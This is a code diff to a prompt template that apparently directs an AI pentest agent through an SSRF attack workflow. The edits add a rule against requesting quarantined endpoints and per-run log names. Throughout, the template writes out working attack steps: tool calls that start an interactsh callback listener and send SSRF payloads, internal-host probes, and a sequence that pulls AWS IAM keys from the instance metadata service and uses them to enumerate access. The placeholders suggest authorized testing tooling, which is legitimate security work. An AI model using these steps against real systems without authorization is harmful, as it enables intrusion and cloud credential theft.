@@ -60,11 +60,13 @@ Cloud providers in scope:      {ssrf_cloud_providers}
 BEFORE firing any payload, pull what recon already discovered:
 
 ```cypher
-MATCH (e:Endpoint) WHERE e.url CONTAINS '<target_host>' RETURN e.url, e.method, e.parameters LIMIT 100
-MATCH (p:Parameter) WHERE p.endpoint CONTAINS '<target_host>' AND (p.name =~ '(?i).*(url|uri|src|dest|redirect|callback|webhook|feed|fetch|target|link|image|avatar|file|document|host|domain|site|path|page|load).*') RETURN p.name, p.location, p.endpoint LIMIT 100
+MATCH (e:Endpoint) WHERE e.baseurl CONTAINS '<target_host>' AND coalesce(e.quarantined, false) = false RETURN e.baseurl + e.path AS url, e.method, e.category, e.has_parameters LIMIT 100
+MATCH (p:Parameter) WHERE p.baseurl CONTAINS '<target_host>' AND (p.category = 'redirect_params' OR p.type = 'url' OR p.name =~ '(?i).*(url|uri|src|dest|redirect|callback|webhook|feed|fetch|target|link|image|avatar|file|document|host|domain|site|path|page|load).*') AND NOT EXISTS {{ MATCH (e:Endpoint {{path: p.endpoint_path, baseurl: p.baseurl}}) WHERE e.user_id = p.user_id AND e.project_id = p.project_id AND coalesce(e.quarantined, false) }} RETURN p.name, p.position, p.baseurl + p.endpoint_path AS endpoint, p.category, p.type LIMIT 100
 MATCH (b:BaseURL) WHERE b.url CONTAINS '<target_host>' RETURN b.url
-MATCH (t:Technology) WHERE t.host CONTAINS '<target_host>' RETURN t.name, t.version
+MATCH (b:BaseURL)-[:HAS_ENDPOINT]->(:Endpoint)-[:USES_TECHNOLOGY]->(t:Technology) WHERE b.url CONTAINS '<target_host>' RETURN DISTINCT t.name, t.version
 ```
+
+A **quarantined** Endpoint (a leaked one-time link or token from an archived URL) is never a target: never request it.
 
 If no graph data exists, surface candidate sinks via response inspection:
 - Open Graph / link previews (submit a URL in user content)
@@ -82,9 +84,11 @@ Build a TodoWrite list of candidate sinks ranked by reachability.
 
 Before any internal probe, ensure you can detect blind egress. This is the foundation for confidence scoring later.
 
+Replace `RUN` with a short random token you pick once for this workflow (for example the output of `openssl rand -hex 4`) and reuse it in every file name: all your chats share your sandbox's `/tmp`, so a fixed name would read another chat's callbacks as this one's.
+
 ```
-kali_shell({{"command": "interactsh-client -server {ssrf_oob_provider} -json -v > /tmp/interactsh.log 2>&1 & echo $!"}})
-kali_shell({{"command": "sleep 5 && head -20 /tmp/interactsh.log"}})
+kali_shell({{"command": "interactsh-client -server {ssrf_oob_provider} -json -v > /tmp/interactsh-RUN.log 2>&1 & echo $!"}})
+kali_shell({{"command": "sleep 5 && head -20 /tmp/interactsh-RUN.log"}})
 ```
 
 **Save the PID** for later cleanup. Read the registered `.{ssrf_oob_provider}` domain from the log - random strings will NOT work, the domain is cryptographically registered with the server.
@@ -93,7 +97,7 @@ Send a baseline external callback to confirm the sink fetches at all:
 
 ```
 execute_curl({{"args": "-s --max-time {ssrf_request_timeout} 'https://TARGET/fetch?url=https://REGISTERED_DOMAIN/ssrf-oracle'"}})
-kali_shell({{"command": "tail -20 /tmp/interactsh.log"}})
+kali_shell({{"command": "tail -20 /tmp/interactsh-RUN.log"}})
 ```
 
 If the callback fires, you have a confirmed-egress oracle. If it does not fire, the sink either does not fetch or egress is blocked. Try alternative parameter names from Step 1 before assuming the sink is dead.
@@ -219,7 +223,7 @@ Then a human summary including: dominant pattern, hardened components, remediati
 
 ```
 kali_shell({{"command": "kill SAVED_INTERACTSH_PID 2>/dev/null"}})
-kali_shell({{"command": "rm -f /tmp/interactsh.log"}})
+kali_shell({{"command": "rm -f /tmp/interactsh-RUN.log"}})
 ```
 
 Set `action='complete'` with the captured findings.
@@ -245,7 +249,7 @@ http://169.254.169.254/latest/dynamic/instance-identity/document
 Extraction sequence:
 1. List role: `GET /latest/meta-data/iam/security-credentials/`
 2. Get keys: `GET /latest/meta-data/iam/security-credentials/<role>` -> AccessKeyId, SecretAccessKey, Token
-3. Use the temporary credentials with `aws-cli` (via execute_code if needed) to enumerate scope.
+3. Use the temporary credentials with `boto3` (via execute_code) to enumerate scope.
 
 **AWS (IMDSv2)** requires a PUT-token. See Step 5 for the header-injection pivot."""
 
@@ -314,7 +318,7 @@ After Step 2 of the main workflow registered an OAST domain, send one probe per 
 
 ```
 execute_curl({"args": "-s --max-time 10 'https://TARGET/fetch?url=http://internal-host:PORT/' &"})
-kali_shell({"command": "tail -50 /tmp/interactsh.log"})
+kali_shell({"command": "tail -50 /tmp/interactsh-RUN.log"})
 ```
 
 Internal hosts that the sink reaches but cannot resolve will produce DNS-only callbacks if the SSRF runs through a local resolver pointed at an attacker-controlled domain. Use:
@@ -353,7 +357,7 @@ A consistent length-differential across runs is a Medium-confidence reachability
 
 ---
 
-**Cleanup:** kill the interactsh PID and remove `/tmp/interactsh.log` at the end of the engagement.
+**Cleanup:** kill the interactsh PID and remove `/tmp/interactsh-RUN.log` at the end of the engagement.
 """
 
 
